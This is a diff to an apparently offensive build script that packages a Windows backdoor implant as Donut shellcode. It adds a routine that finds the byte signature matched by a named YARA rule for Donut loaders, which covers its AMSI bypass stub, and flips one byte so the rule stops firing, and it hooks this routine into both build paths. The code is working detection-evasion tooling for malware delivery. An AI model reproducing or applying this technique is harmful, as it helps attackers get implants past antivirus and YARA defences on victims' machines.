@@ -175,6 +175,34 @@ def patch_implant(cfg: dict) -> bool:
     ok(f"backdoors/implant/implant_patched.exe  ({dest.stat().st_size // 1024} KB)")
     return True
 
+# ── Donut stub YARA patch ─────────────────────────────────────────────────────────
+# Windows_Trojan_Donutloader_f40e3759 — 18-byte sequence present in every Donut
+# output that embeds the AMSI bypass patch.  Byte 0 is a length field (6 = write
+# 6 bytes to AmsiScanBuffer).  Changing it to 7 causes Donut to write one extra
+# harmless byte after the 'ret'; the YARA rule no longer matches.
+_DONUT_YARA_SIG = bytes([
+    0x06, 0xB8, 0x03, 0x40, 0x00, 0x80, 0xC3,
+    0x4C, 0x8B, 0x49, 0x10, 0x49, 0x8B, 0x81,
+    0x30, 0x08, 0x00, 0x00,
+])
+
+def _patch_donut_stub(path: Path) -> bool:
+    data = bytearray(path.read_bytes())
+    idx  = -1
+    sig  = _DONUT_YARA_SIG
+    for i in range(len(data) - len(sig) + 1):
+        if data[i:i + len(sig)] == sig:
+            idx = i
+            break
+    if idx == -1:
+        info("Donut YARA signature not found in output — no patch needed")
+        return True
+    data[idx] = 0x07          # length field: 6 → 7 (breaks YARA, harmless at runtime)
+    path.write_bytes(bytes(data))
+    ok(f"Donut stub patched at 0x{idx:x}  (Windows_Trojan_Donutloader_f40e3759 neutralised)")
+    return True
+
+
 def _find_donut() -> str | None:
     """Return path to donut binary: tools/donut build > system PATH."""
     local = ROOT / "tools" / "donut" / "donut"
@@ -195,7 +223,7 @@ def donut_implant() -> bool:
     if donut_bin:
         if run_cmd([donut_bin, "-i", str(src), "-o", str(out), "-a", "2", "-e", "3", "-b", "1"]):
             ok(f"backdoors/implant/beacon.bin  ({out.stat().st_size // 1024} KB)")
-            return True
+            return _patch_donut_stub(out)
         err("donut binary failed.")
         return False
 
@@ -213,7 +241,7 @@ def donut_implant() -> bool:
             "sh", "-c", docker_cmd,
         ]):
             ok(f"backdoors/implant/beacon.bin  ({out.stat().st_size // 1024} KB)")
-            return True
+            return _patch_donut_stub(out)
         err("Docker donut run failed.")
         return False
 
